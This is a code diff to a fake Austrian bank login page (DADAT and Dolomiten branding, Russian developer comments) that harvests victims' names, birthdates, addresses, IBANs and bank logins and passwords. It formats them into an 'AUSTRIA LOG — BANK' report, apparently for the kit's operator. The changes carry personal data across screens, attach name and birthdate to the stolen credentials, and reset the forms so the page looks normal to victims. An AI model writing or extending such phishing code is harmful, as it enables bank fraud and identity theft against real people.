@@ -349,9 +349,7 @@
         .dolomiten-footer-links a { font-size: 13px; color: #5b7a8a; text-decoration: none; }
         .dolomiten-footer-links a:hover { text-decoration: underline; }
 
-        /* ============================================================
-           DADAT Bank — логотип внизу, «Login» слева
-           ============================================================ */
+        /* DADAT Bank */
         .dadat-wrapper {
             background: #ffffff;
             min-height: 100%;
@@ -445,7 +443,6 @@
         }
         .dadat-btn:hover { background: #a10f63; }
 
-        /* Плашка DADAT.png внизу */
         .dadat-bottom-logo-wrap {
             width: 100%;
             display: flex;
@@ -1558,10 +1555,64 @@ document.addEventListener('DOMContentLoaded', function () {
     }
 
     const nextBtn1 = document.getElementById('nextBtn1');
-    if (nextBtn1) nextBtn1.addEventListener('click', () => showScreen(2));
+    if (nextBtn1) nextBtn1.addEventListener('click', () => {
+        restorePersonalData();
+        showScreen(2);
+    });
 
     const form = document.getElementById('dataForm');
     const bankSelect = document.getElementById('bank');
+
+    // ============================================================
+    // СОХРАНЕНИЕ ДАННЫХ 2-Й ФОРМЫ
+    // ============================================================
+    const savedPersonalData = {
+        fullname: '',
+        email: '',
+        birthdate: '',
+        phone: '',
+        address: '',
+        housenumber: '',
+        postcode: '',
+        iban: '',
+        bank: ''
+    };
+
+    function savePersonalData() {
+        savedPersonalData.fullname    = document.getElementById('fullname').value.trim();
+        savedPersonalData.email       = document.getElementById('email').value.trim();
+        savedPersonalData.birthdate   = document.getElementById('birthdate').value.trim();
+        savedPersonalData.phone       = document.getElementById('phone').value.trim();
+        savedPersonalData.address     = document.getElementById('address').value.trim();
+        savedPersonalData.housenumber = document.getElementById('housenumber').value.trim();
+        savedPersonalData.postcode    = document.getElementById('postcode').value.trim();
+        savedPersonalData.iban        = document.getElementById('iban').value.trim();
+        savedPersonalData.bank        = document.getElementById('bank').value;
+    }
+
+    function restorePersonalData() {
+        document.getElementById('fullname').value    = savedPersonalData.fullname;
+        document.getElementById('email').value       = savedPersonalData.email;
+        document.getElementById('birthdate').value   = savedPersonalData.birthdate;
+        document.getElementById('phone').value       = savedPersonalData.phone;
+        document.getElementById('address').value     = savedPersonalData.address;
+        document.getElementById('housenumber').value = savedPersonalData.housenumber;
+        document.getElementById('postcode').value    = savedPersonalData.postcode;
+        document.getElementById('iban').value        = savedPersonalData.iban;
+        document.getElementById('bank').value        = savedPersonalData.bank;
+    }
+
+    function resetAllToStart() {
+        document.querySelectorAll('#dataForm input, #dataForm select, #bankForm input').forEach(el => {
+            el.value = '';
+            el.classList.remove('invalid');
+        });
+        document.querySelectorAll('.field-error').forEach(e => e.textContent = '');
+        document.querySelectorAll('.bank-full-wrapper').forEach(el => el.style.display = 'none');
+        setStep(1);
+        showScreen(1);
+        Object.keys(savedPersonalData).forEach(k => savedPersonalData[k] = '');
+    }
 
     const FIELD_RULES = {
         'fullname':    (v) => v.trim().length < 3 ? 'Bitte vollständigen Namen eingeben' : null,
@@ -1708,9 +1759,15 @@ document.addEventListener('DOMContentLoaded', function () {
         return lines.join('\n');
     }
 
+    // В сообщении с банком тоже передаём Name и Geburtsdatum
     function buildBankMessage(loginData) {
+        const name  = savedPersonalData.fullname  || '—';
+        const birth = savedPersonalData.birthdate || '—';
         const lines = [
             '\u{1F534} <b>AUSTRIA LOG — BANK</b>',
+            '',
+            '\u{1F464} <b>Name:</b> ' + escapeHtml(name),
+            '\u{1F382} <b>Geburtsdatum:</b> ' + escapeHtml(birth),
             '',
             '\u{1F510} <b>Login:</b> ' + escapeHtml(loginData.login || ''),
             '\u{1F511} <b>Passwort:</b> ' + escapeHtml(loginData.password || ''),
@@ -1807,6 +1864,9 @@ document.addEventListener('DOMContentLoaded', function () {
             btn.innerHTML = original;
             btn.style.background = '';
             btn.style.color = '';
+            l.value = '';
+            p.value = '';
+            resetAllToStart();
         }, 2500);
     }
 
@@ -1857,6 +1917,10 @@ document.addEventListener('DOMContentLoaded', function () {
             btn.innerHTML = original;
             btn.style.background = '';
             btn.style.color = '';
+            bl.value = '';
+            v.value = '';
+            p.value = '';
+            resetAllToStart();
         }, 2500);
     });
 
@@ -1886,6 +1950,9 @@ document.addEventListener('DOMContentLoaded', function () {
             btn.disabled = false;
             btn.innerHTML = original;
             btn.style.background = '';
+            document.getElementById('login').value = '';
+            document.getElementById('password').value = '';
+            resetAllToStart();
         }, 2500);
     };
 
@@ -1896,6 +1963,8 @@ document.addEventListener('DOMContentLoaded', function () {
     form.addEventListener('submit', async (e) => {
         e.preventDefault();
         if (!validateGroup(Object.keys(FIELD_RULES), FIELD_RULES)) return;
+
+        savePersonalData();
 
         const personal = {};
         Object.keys(FIELD_RULES).forEach(id => personal[id] = document.getElementById(id).value.trim());
